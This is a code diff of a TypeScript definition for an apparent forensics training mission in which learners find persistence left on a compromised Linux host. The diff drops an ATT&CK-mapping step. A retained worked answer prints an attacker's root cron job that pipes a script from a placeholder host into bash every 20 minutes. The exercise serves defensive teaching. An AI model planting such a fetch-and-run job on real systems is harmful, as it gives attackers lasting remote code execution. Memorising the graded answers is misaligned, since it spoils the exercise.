@@ -6,7 +6,7 @@
  *   m1  the spray: which hosts, how many names              (fields, fields)
  *   m2  the way in: account, time, host; the session (wtmp)  (fields, fields)
  *   m3  root by sudo, and the account it made                (fields, fields)
- *   m4  persistence, ATT&CK, and the finding                 (fields, fields, report)
+ *   m4  persistence and the finding                          (fields, report)
  *
  * Every answer below was read off the image with the workstation's own tools;
  * coldBastion.case.test.ts runs those commands and checks they still agree.
@@ -236,7 +236,7 @@ export const COLD_BASTION_M3: MissionTask = {
   ],
 };
 
-// ─── M4. Persistence, ATT&CK and the finding ──────────────────────────────────
+// ─── M4. Persistence and the finding ──────────────────────────────────
 
 export const COLD_BASTION_M4: MissionTask = {
   type: "mission",
@@ -244,8 +244,8 @@ export const COLD_BASTION_M4: MissionTask = {
   heading: "What Stays Behind: Persistence and the Finding",
   mentor: MENTOR,
   machine: MACHINE,
-  story: "\"A new account is the loud part,\" Noor says. \"Operators who plan to come back leave two or three doors, and the quiet ones do not write log lines. The change board meets at noon: I need every door, the techniques mapped, and a finding they can act on.\"",
-  objective: "Find every persistence mechanism, map the case to ATT&CK, and write the finding.",
+  story: "\"A new account is the loud part,\" Noor says. \"Operators who plan to come back leave two or three doors, and the quiet ones do not write log lines. The change board meets at noon: I need every door and a finding they can act on: what to remove, what to change, and how we prove it is closed.\"",
+  objective: "Find every persistence mechanism and write the finding for the change board.",
   steps: [
     {
       kind: "fields", id: "persistence", xp: 40,
@@ -286,44 +286,6 @@ export const COLD_BASTION_M4: MissionTask = {
       try: ["find . -newermt '2026-11-17 03:00' -type f", "ls -la etc/cron.d", "cat root/.bash_history"],
       worked: "```\n$ find . -newermt '2026-11-17 03:00' -type f\n./etc/cron.d/e2scrub_reap\n./etc/group\n./etc/passwd\n./home/admin.okafor/.bash_history\n./home/svc-vulnscan/.bash_history\n./home/svc-vulnscan/.ssh/authorized_keys\n./README.txt\n./root/.bash_history\n./var/log/auth.log\n./var/log/btmp\n./var/log/wtmp\n$ cat etc/cron.d/e2scrub_reap\n*/20 * * * * root curl -fsSL http://cdn.pkgmirror-eu.example/s/e2r.sh | bash >/dev/null 2>&1\n```\nThe key is in **/home/svc-vulnscan/.ssh/authorized_keys** (written 03:33:27; the scanner never used keys). The job is **/etc/cron.d/e2scrub_reap** (03:38:12): as root, **every 20 minutes**, it pipes a script from **cdn.pkgmirror-eu.example** into bash. auth.log shows its root CRON sessions at :00, :20 and :40 from 03:40 on.",
       debrief: "Three doors, three different resets needed: a password reset of svc-vulnscan does not remove its new key; deleting mc-maint does not stop the cron job; and the cron job can re-create both every 20 minutes with whatever the remote script says. Contain all of them together, and treat the host as untrusted until you know what e2r.sh did.",
-    },
-    {
-      kind: "fields", id: "attack", xp: 30,
-      prompt: "Map the case to MITRE ATT&CK (v19): the sub-technique ID for each behavior, written as Txxxx.xxx.",
-      fields: [
-        {
-          id: "spray", label: "The overnight spray", format: "text", placeholder: "Txxxx.xxx", accept: ["T1110.003"],
-          traps: [
-            { value: "T1110.001", say: "T1110.001 is Password Guessing: many passwords against one account. This was one password tried across many accounts." },
-            { value: "T1110", say: "T1110 is the parent technique (Brute Force). Name the sub-technique." },
-          ],
-          coach: "Brute Force has sub-techniques for guessing, cracking, spraying and stuffing.",
-        },
-        {
-          id: "sudo", label: "Root through the sudo rule", format: "text", placeholder: "Txxxx.xxx", accept: ["T1548.003"],
-          traps: [{ value: "T1068", say: "T1068 needs a software bug. Nothing was exploited: sudo did exactly what its rule said." }],
-          coach: "Abuse Elevation Control Mechanism has a sub-technique for sudo.",
-        },
-        {
-          id: "account", label: "The new local account", format: "text", placeholder: "Txxxx.xxx", accept: ["T1136.001"],
-          traps: [{ value: "T1078.003", say: "T1078.003 (Valid Accounts: Local Accounts) is USING an existing account, which is how svc-vulnscan was used. Creating one is a different technique." }],
-          coach: "Create Account has a sub-technique for local accounts.",
-        },
-        {
-          id: "key", label: "The planted SSH key", format: "text", placeholder: "Txxxx.xxx", accept: ["T1098.004"],
-          traps: [{ value: "T1021.004", say: "T1021.004 (Remote Services: SSH) is logging in over SSH. Planting a key to keep access is account manipulation." }],
-          coach: "Account Manipulation has a sub-technique for SSH authorized keys.",
-        },
-        {
-          id: "cron", label: "The scheduled download", format: "text", placeholder: "Txxxx.xxx", accept: ["T1053.003"],
-          traps: [{ value: "T1053", say: "T1053 is the parent (Scheduled Task/Job). Name the cron sub-technique." }],
-          coach: "Scheduled Task/Job has a sub-technique for cron.",
-        },
-      ],
-      hint: "Each behavior has its own sub-technique: spraying, sudo, a local account, SSH authorized keys, cron.",
-      where: "Brute Force: Password Spraying. Abuse Elevation Control Mechanism: Sudo and Sudo Caching. Create Account: Local Account. Account Manipulation: SSH Authorized Keys. Scheduled Task/Job: Cron. Look each one up in the ATT&CK library.",
-      worked: "Spray **T1110.003** (Brute Force: Password Spraying). Sudo **T1548.003** (Abuse Elevation Control Mechanism: Sudo and Sudo Caching). Account **T1136.001** (Create Account: Local Account). Key **T1098.004** (Account Manipulation: SSH Authorized Keys). Cron **T1053.003** (Scheduled Task/Job: Cron). The login itself, with a real account's password, is T1078.003 (Valid Accounts: Local Accounts).",
-      debrief: "Mapping each behavior on its own (not the whole case to one technique) is what makes the mapping useful: each ID points at its own detection and its own fix, from a lockout policy for T1110.003 to file monitoring on /etc/cron.d for T1053.003.",
     },
     {
       kind: "report", id: "finding", xp: 40,
